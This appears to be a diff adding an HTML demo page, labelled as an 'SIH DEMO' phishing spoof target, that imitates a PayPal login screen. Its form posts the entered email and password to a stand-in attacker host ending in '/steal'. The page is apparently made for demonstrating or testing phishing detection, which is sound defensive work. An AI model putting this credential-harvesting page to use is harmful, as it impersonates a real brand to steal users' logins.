@@ -1,0 +1,101 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Demo PayPal Portal - Spoof Target</title>
+    <style>
+        body {
+            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            background-color: #f7f9fa;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .container {
+            width: 380px;
+            background: white;
+            border: 1px solid #e1e4e6;
+            border-radius: 12px;
+            padding: 40px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.05);
+            text-align: center;
+        }
+        .banner {
+            background-color: #fce8e6;
+            border: 1px solid #ea4335;
+            color: #c5221f;
+            font-size: 11px;
+            font-weight: bold;
+            padding: 8px;
+            border-radius: 6px;
+            margin-bottom: 20px;
+            text-transform: uppercase;
+        }
+        .logo {
+            font-size: 28px;
+            font-weight: bold;
+            color: #003087;
+            font-style: italic;
+            margin-bottom: 30px;
+        }
+        .input-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+        label {
+            font-size: 12px;
+            color: #6c7378;
+            font-weight: bold;
+            display: block;
+            margin-bottom: 6px;
+        }
+        input {
+            width: 100%;
+            box-sizing: border-box;
+            padding: 12px;
+            border: 1px solid #9ca2a6;
+            border-radius: 6px;
+            font-size: 14px;
+            outline: none;
+        }
+        input:focus {
+            border-color: #0070ba;
+        }
+        button {
+            width: 100%;
+            background-color: #0070ba;
+            color: white;
+            border: none;
+            padding: 14px;
+            font-size: 14px;
+            font-weight: bold;
+            border-radius: 20px;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+        button:hover {
+            background-color: #005ea6;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="banner">[SIH DEMO] Phishing Spoof Target</div>
+        <div class="logo">Paypal</div>
+        <form action="http://sih-attacker-controlled.com/steal" method="POST">
+            <div class="input-group">
+                <label for="email">Email or mobile number</label>
+                <input type="text" id="email" name="email" placeholder="email@domain.com" required>
+            </div>
+            <div class="input-group">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Password" required>
+            </div>
+            <button type="submit">Log In</button>
+        </form>
+    </div>
+</body>
+</html>
